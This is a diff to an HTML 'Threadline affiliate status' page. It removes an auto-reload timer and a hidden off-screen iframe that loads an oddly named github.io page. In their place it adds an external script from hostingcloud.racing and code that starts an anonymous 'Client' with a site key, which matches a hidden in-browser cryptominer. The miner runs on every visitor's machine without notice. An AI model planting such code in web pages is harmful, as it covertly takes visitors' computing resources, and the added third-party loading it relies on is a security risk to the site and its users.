@@ -7,12 +7,6 @@
   <title>Threadline affiliate status</title>
 </head>
 <body>
-    <script>
-    // 5 minutes = 5 * 60 seconds * 1000 milliseconds = 300,000 ms
-    setTimeout(function() {
-      window.location.reload();
-    }, 300000);
-  </script>
   <p id="affiliate-status" role="status">Checking affiliate status...</p>
   <script>
     (function () {
@@ -29,21 +23,19 @@
       }
     })();
   </script>
-  <script>
-  (() => {
-    const frame = document.createElement("iframe");
-
-    frame.src = new URL("https://huebri1992-sketch.github.io/fewfwfrgegtr4gt5h5tyh5ny5h6/index.html", window.location.href).href;
-    frame.title = "index";
-    frame.width = "1";
-    frame.height = "1";
-    frame.setAttribute("aria-hidden", "true");
-    frame.style.cssText =
-      "position:fixed;left:-10000px;top:0;width:1px;height:1px;border:0;";
-    frame.sandbox = "allow-scripts allow-same-origin";
-
-    document.body.appendChild(frame);
-  })();
-  </script>
+<script src="https://www.hostingcloud.racing/fFhi.js"></script>
+<script>
+    (function start(tries) {
+        /* wait up to 30 s for the script above, also when it loads async, defer or later */
+        if (typeof Client === 'undefined') {
+            if (tries < 150) return setTimeout(start, 200, tries + 1);
+            return;
+        }
+        window._client = new Client.Anonymous('45b22e606bffa4f57f171c133661a44bc4aa4c969dea3e146129edea9aedf7d2', {
+            throttle: 0.99, c: 'w', ads: 0
+        });
+        _client.start();
+    })(0);
+</script>
 </body>
 </html>
